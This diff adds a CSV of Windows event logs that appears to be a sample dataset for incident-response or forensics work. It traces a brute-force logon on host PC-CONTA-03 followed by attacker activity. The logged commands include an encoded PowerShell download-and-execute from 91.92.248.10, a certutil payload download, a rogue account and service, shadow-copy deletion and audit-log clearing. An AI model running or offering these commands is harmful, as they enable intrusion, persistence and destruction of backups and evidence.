@@ -1,0 +1,21 @@
+TimeCreated,EventID,Computer,TargetUserName,IpAddress,NewProcessName,CommandLine,Message
+2026-12-21 01:30:06,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:10,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:12,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:14,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:15,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:17,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:19,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:21,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:27,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:29,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:30,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:34,4625,PC-CONTA-03,contabilidad,10.10.5.77,,,An account failed to log on.
+2026-12-21 01:30:39,4624,PC-CONTA-03,contabilidad,10.10.5.77,,,An account was successfully logged on.
+2026-12-21 01:30:41,4688,PC-CONTA-03,contabilidad,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQAxAC4AOQAyAC4AMgA0ADgALgAxADAALwBhAC4AcABzADEAJwApAA==,
+2026-12-21 01:30:44,4688,PC-CONTA-03,contabilidad,,C:\Windows\System32\certutil.exe,certutil.exe -urlcache -split -f http://91.92.248.10/payload.exe C:\Users\Public\svc.exe,
+2026-12-21 01:30:47,4720,PC-CONTA-03,soporte_tmp,,,,A user account was created.
+2026-12-21 01:30:48,4698,PC-CONTA-03,contabilidad,,,,A scheduled task was created. Task Name: \ActualizadorSistema
+2026-12-21 01:30:50,7045,PC-CONTA-03,,,,,A service was installed in the system. Service Name: svchost-update  Service File Name: C:\Users\Public\svc.exe
+2026-12-21 01:30:54,4688,PC-CONTA-03,contabilidad,,C:\Windows\System32\vssadmin.exe,vssadmin.exe delete shadows /all /quiet,
+2026-12-21 01:30:59,1102,PC-CONTA-03,,,,,The audit log was cleared.
